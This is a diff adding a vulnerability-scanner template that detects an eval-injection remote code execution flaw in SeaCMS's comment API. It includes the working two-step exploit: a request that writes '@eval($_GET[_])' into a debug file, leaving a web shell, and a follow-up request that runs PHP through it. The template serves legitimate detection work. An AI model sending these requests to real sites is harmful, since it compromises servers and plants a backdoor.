@@ -1,0 +1,90 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-xopc-seacms-comment-api-index-php-rce
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: /comment/api/index.php?gid=1&page=2&rlist[]=*hex/@eval($_GET[_])%3B%3F%3E
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: rlist 参数注入 eval 触发错误，将攻击载荷写入错误追踪文件
+    ExecuteCondition: ''
+  - Method: GET
+    Url: '/data/mysqli_error_trace.php?_=printf(md5("tsqx39ka"))%3B'
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: 访问被污染的错误追踪文件，验证 PHP 代码执行回显 md5 标记
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: status
+    ResponseIndex: 0
+    Target: status
+    Condition: contains
+    Content: '200'
+    Logic: ''
+    SpecialRules: []
+  - MatchType: status
+    ResponseIndex: 1
+    Target: status
+    Condition: contains
+    Content: '200'
+    Logic: and
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: 5d08f8a0233c0f2b81a917af9ee94e2b
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: ''
+CvssScore: '9.8'
+Fingerprint: ''
+Lang: [php]
+Tags: [rce]
+TagStatus: auto
+TagSource: auto
+CvssVector: ''
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: SeaCMS comment/api/index.php eval 注入远程代码执行（取回验证）
+    Description: |
+      SeaCMS（9.9.2 之前版本）/comment/api/index.php 的 rlist 参数未过滤，
+      攻击载荷经 hex 转换后进入 @eval 执行；同时 eval 报错内容被写入
+      /data/mysqli_error_trace.php 调试文件，再次访问该文件时其中代码被执行。
+      判定依据（**两步取回验证**）：第 1 步注入 eval 载荷；第 2 步访问错误追踪文件
+      并通过 _ 参数执行 printf(md5("tsqx39ka"))，只有 PHP 代码真的被执行、
+      响应回显 5d08f8a0233c0f2b81a917af9ee94e2b 才判定漏洞，误报率极低。
+      已知边界：依赖目标未删除 mysqli_error_trace.php 调试文件；关闭 debug
+      或已删除该文件的实例会漏报。
+    Solution: |
+      升级 SeaCMS 到 9.9.2 及以上版本；对 rlist 等参数做严格过滤，线上环境
+      关闭 debug 并删除 mysqli_error_trace.php。
+  en:
+    Name: SeaCMS comment/api/index.php eval Injection Remote Code Execution (Fetch-back Verify)
+    Description: |
+      In SeaCMS versions before 9.9.2, the rlist parameter of /comment/api/index.php is
+      unfiltered and reaches @eval after hex transformation; eval errors are also written
+      to the /data/mysqli_error_trace.php debug file whose content executes on a later
+      visit.
+      Detection (two-step fetch-back): step 1 injects the eval payload; step 2 visits the
+      error-trace file with _=printf(md5("tsqx39ka")). A hit requires the PHP code to
+      actually execute and echo 5d08f8a0233c0f2b81a917af9ee94e2b, so false positives are
+      minimal.
+      Known limits: requires the mysqli_error_trace.php debug file to still exist;
+      instances with debug disabled or the file removed will be missed.
+    Solution: |
+      Upgrade SeaCMS to 9.9.2 or later; strictly filter parameters like rlist, disable
+      debug in production and delete mysqli_error_trace.php.
